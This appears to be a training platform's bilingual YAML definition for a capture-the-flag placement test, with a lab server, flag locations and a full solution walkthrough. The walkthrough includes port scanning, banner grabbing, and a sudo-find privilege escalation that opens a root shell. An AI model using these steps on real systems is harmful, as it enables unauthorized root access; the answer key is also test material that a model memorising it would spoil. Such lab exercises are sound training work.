@@ -1,0 +1,153 @@
+id: p00-prova-pratica
+path: ingresso
+area: linux
+level: base
+score: 2
+order: 0
+tags: [placement, nmap, http, ssh, sudo]
+guides: [terminale]
+title: {it: "Test di ingresso: prova pratica", en: "Placement test: hands-on check"}
+summary:
+  it: "Quattro prove brevi su un solo server. Ogni flag conferma un'area del test teorico."
+  en: "Four short tasks on a single server. Each flag confirms one area of the theory test."
+briefing:
+  it: |
+    Questa prova conferma sul campo i risultati del test teorico. Ogni flag sblocca un'area:
+    senza la flag, l'area resta valutata al massimo **Base** anche se il test teorico è andato bene.
+
+    Bersaglio: **10.66.2.10** (rete 10.66.2.0/24). Account di prova: `candidato` / `Ingresso2026`.
+
+    | Area | Prova |
+    |---|---|
+    | Reti | Un servizio ascolta su una porta non standard e si presenta con un banner. Trovalo e leggilo. |
+    | Web | Il sito sulla porta 8080 nasconde un'area riservata. Il codice della pagina parla. |
+    | Linux | Entra con l'account di prova: nella tua home c'è qualcosa di nascosto. |
+    | PrivEsc | Diventa root (o leggi come root) e prendi la flag in `/root/flag.txt`. |
+
+    Nessun suggerimento: è una misura del tuo livello, non un esercizio.
+  en: |
+    This task confirms the theory test results in practice. Each flag unlocks one area:
+    without its flag, an area is capped at **Basic** even if the theory went well.
+
+    Target: **10.66.2.10** (network 10.66.2.0/24). Test account: `candidato` / `Ingresso2026`.
+
+    | Area | Task |
+    |---|---|
+    | Network | A service listens on a non-standard port and announces itself with a banner. Find and read it. |
+    | Web | The site on port 8080 hides a restricted area. The page source talks. |
+    | Linux | Log in with the test account: something is hidden in your home. |
+    | PrivEsc | Become root (or read as root) and grab the flag in `/root/flag.txt`. |
+
+    No hints: this measures your level, it is not an exercise.
+networks:
+  - {name: lan, subnet: 10.66.2.0/24, attacker: true}
+hosts:
+  - name: box
+    build: box
+    hostname: ingresso
+    ips: {lan: 10.66.2.10}
+    mem_mb: 64
+    cpus: 0.5
+flags:
+  - {id: network, title: {it: "Reti: banner", en: "Network: banner"}, points: 10, host: box, path: /srv/banner/flag, mode: "0644"}
+  - {id: web, title: {it: "Web: area riservata", en: "Web: restricted area"}, points: 10, host: box, path: /var/www/area-riservata/flag.txt, mode: "0644"}
+  - {id: linux, title: {it: "Linux: file nascosto", en: "Linux: hidden file"}, points: 10, host: box, path: /home/candidato/.config/.memo, owner: "candidato:candidato", mode: "0600"}
+  - {id: privesc, title: {it: "PrivEsc: root", en: "PrivEsc: root"}, points: 10, host: box, path: /root/flag.txt, owner: "root:root", mode: "0600"}
+
+solution:
+  it: |
+    ## 1. Reti: il banner (porta non standard)
+    Scansiona **tutte** le 65535 porte, perché quella giusta non è tra le 1000 più comuni che nmap controlla di default:
+    ```
+    nmap -p- 10.66.2.10
+    ```
+    Trovi aperte 22 (SSH), 8080 (web) e **31337**. Collegati e leggi cosa dice il servizio:
+    ```
+    nc 10.66.2.10 31337
+    ```
+    Il banner contiene la flag. *Perché funziona:* molti servizi si presentano appena ti connetti, e quel messaggio rivela nome e versione del software (qui, anche un segreto).
+
+    ## 2. Web: l'area riservata
+    Guarda il **codice sorgente** della pagina, non solo quello che mostra il browser:
+    ```
+    curl http://10.66.2.10:8080/
+    ```
+    C'è un commento HTML dimenticato: `<!-- ... /area-riservata/flag.txt -->`. Aprilo:
+    ```
+    curl http://10.66.2.10:8080/area-riservata/flag.txt
+    ```
+    *Lezione:* i commenti HTML arrivano a chiunque visiti il sito. Non vanno mai usati per note interne.
+
+    ## 3. Linux: il file nascosto
+    Entra con l'account di prova (password `Ingresso2026`):
+    ```
+    ssh candidato@10.66.2.10
+    ```
+    In Linux i file che iniziano con un punto sono nascosti a un semplice `ls`. Usa `-a` (e `-R` per scendere nelle cartelle):
+    ```
+    ls -laR ~
+    cat ~/.config/.memo
+    ```
+
+    ## 4. PrivEsc: diventare root
+    Il primo controllo da fare sempre: cosa ti lascia eseguire `sudo`?
+    ```
+    sudo -l
+    ```
+    Risposta: `(root) NOPASSWD: /usr/bin/find`. Sembra innocuo, ma `find` può **eseguire comandi** con l'opzione `-exec`, e con sudo li esegue come root:
+    ```
+    sudo find /root -name flag.txt -exec cat {} \;
+    ```
+    Oppure apri direttamente una shell di root: `sudo find . -exec /bin/sh \; -quit` (poi `id` mostra `uid=0(root)`).
+    *Lezione:* il sito **GTFOBins** elenca i programmi che, concessi via sudo, permettono di uscire e diventare root. Dare sudo su `find`, `vim`, `less`, `tar`… equivale a dare root.
+
+    ## Cosa succede ora
+    Le aree di cui non hai inviato la flag *prima* di arrenderti restano valutate **Base**: i moduli relativi non vengono segnati come già superati. È il risultato giusto: sono proprio le cose da studiare nel percorso Fondamenti.
+  en: |
+    ## 1. Network: the banner (non-standard port)
+    Scan **all** 65535 ports, because the right one is not among the 1000 common ones nmap checks by default:
+    ```
+    nmap -p- 10.66.2.10
+    ```
+    You find 22 (SSH), 8080 (web) and **31337** open. Connect and read what the service says:
+    ```
+    nc 10.66.2.10 31337
+    ```
+    The banner contains the flag. *Why it works:* many services greet you on connect, and that message reveals software name and version (here, a secret too).
+
+    ## 2. Web: the restricted area
+    Look at the page **source code**, not just what the browser renders:
+    ```
+    curl http://10.66.2.10:8080/
+    ```
+    There is a forgotten HTML comment: `<!-- ... /area-riservata/flag.txt -->`. Open it:
+    ```
+    curl http://10.66.2.10:8080/area-riservata/flag.txt
+    ```
+    *Lesson:* HTML comments reach every visitor. Never use them for internal notes.
+
+    ## 3. Linux: the hidden file
+    Log in with the test account (password `Ingresso2026`):
+    ```
+    ssh candidato@10.66.2.10
+    ```
+    On Linux, files starting with a dot are hidden from a plain `ls`. Use `-a` (and `-R` to recurse):
+    ```
+    ls -laR ~
+    cat ~/.config/.memo
+    ```
+
+    ## 4. PrivEsc: becoming root
+    Always check first: what does `sudo` let you run?
+    ```
+    sudo -l
+    ```
+    Answer: `(root) NOPASSWD: /usr/bin/find`. It looks harmless, but `find` can **run commands** with `-exec`, and under sudo it runs them as root:
+    ```
+    sudo find /root -name flag.txt -exec cat {} \;
+    ```
+    Or open a root shell directly: `sudo find . -exec /bin/sh \; -quit` (then `id` shows `uid=0(root)`).
+    *Lesson:* **GTFOBins** lists programs that, granted through sudo, let you escape to root. Sudo on `find`, `vim`, `less`, `tar`… is the same as giving root.
+
+    ## What happens now
+    Areas whose flag you did not submit *before* giving up stay rated **Basic**: their modules are not marked as already passed. That is the right outcome: they are exactly what the Fundamentals path teaches.
